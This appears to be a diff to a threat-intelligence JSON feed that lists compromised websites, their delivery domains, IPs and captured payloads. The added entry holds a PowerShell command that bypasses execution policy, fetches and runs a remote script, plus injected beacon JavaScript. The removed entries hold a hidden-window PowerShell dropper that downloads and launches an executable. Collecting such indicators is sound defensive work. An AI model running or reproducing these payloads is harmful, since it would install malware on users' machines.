@@ -1,5 +1,41 @@
 [
   {
+    "UrlDomain": "www.maruthiclient.shipcube.com",
+    "DeliveryUrl": [
+      "vendor-application.com",
+      "delivery-js-static.com",
+      "document.head.appendchild"
+    ],
+    "PayloadUrl": [
+      "https://vendor-application.com/sCneA",
+      "https://delivery-js-static.com"
+    ],
+    "IP": [
+      "68.66.229.60"
+    ],
+    "Related": [
+      {
+        "Value": "https://delivery-js-static.com/e.js?_=1796266520174",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://delivery-js-static.com/api/js/beacon/35851b89778e5596?event=visit&amp;note=&amp;page=https%3a%2f%2fwww.maruthiclient.shipcube.com%2flogin&amp;ref=&amp;_=1796266522507",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://delivery-js-static.com/api/js/beacon/35851b89778e5596?event=click&amp;note=&amp;page=https%3a%2f%2fwww.maruthiclient.shipcube.com%2flogin&amp;ref=&amp;_=1796266524675",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "powershell -ep bypass -c \\\"$f=Join-Path $env:TEMP 's.ps1';&(Join-Path $env:Windir 'system32\\\\curl.exe') -sk -o $f 'https://vendor-application[.]com/sCneA';. $f\\\"\"; (function(){var C=\"35851b89778e5596\",B=\"https://delivery-js-static[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _capClick(t){if(!t)return false;if(t.id===\"cfm-cb\"||t.id===\"cfm-ck\")return true;if(t.closest&&(t.closest(\"#cfm-cb\")||t.closest(\"#cfm-ck\")||t.closest(\".checkbox-window\")||t.closest(\".checkbox-container\")))return true;return false;}function _rid(n){var c='abcdefghijklmnopqrstuvwxyz0123456789',s='';for(var i=0;i",
+    "ResolvedDownloadUrl": [
+      "https://vendor-application.com/sCneA",
+      "https://delivery-js-static.com"
+    ],
+    "ReportId": "cmx6ypwnr0dkc0oml6lass6cj",
+    "ScannedAt": "2026-12-03T02:55:39.751000+00:00"
+  },
+  {
     "UrlDomain": "essencials.com.br",
     "DeliveryUrl": [
       "likingdropout.site",
@@ -10627,62 +10663,5 @@
     ],
     "ReportId": "cmwwz4un60b1n0omlxioear0m",
     "ScannedAt": "2026-11-26T03:09:35.215000+00:00"
-  },
-  {
-    "UrlDomain": "sogut-haber.cyou",
-    "DeliveryUrl": [
-      "friendsoftorreabbey.com"
-    ],
-    "PayloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "IP": [
-      "172.67.188.11"
-    ],
-    "Related": [],
-    "Payload": "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "ReportId": "cmwwyib3y0aqw0omlw31agzle",
-    "ScannedAt": "2026-11-26T02:52:03.435000+00:00"
-  },
-  {
-    "UrlDomain": "yavuzeli-haber.com.tr",
-    "DeliveryUrl": [
-      "friendsoftorreabbey.com"
-    ],
-    "PayloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "IP": [
-      "172.67.163.69"
-    ],
-    "Related": [],
-    "Payload": "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "ReportId": "cmwwybvod0agb0omloac6ivot",
-    "ScannedAt": "2026-11-26T02:47:03.519000+00:00"
-  },
-  {
-    "UrlDomain": "tesisatkacagibulmak.cyou",
-    "DeliveryUrl": [
-      "friendsoftorreabbey.com"
-    ],
-    "PayloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "IP": [
-      "188.114.96.0"
-    ],
-    "Related": [],
-    "Payload": "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "ReportId": "cmwwy98ei0add0omlap6z4hor",
-    "ScannedAt": "2026-11-26T02:45:00.010000+00:00"
   }
 ]
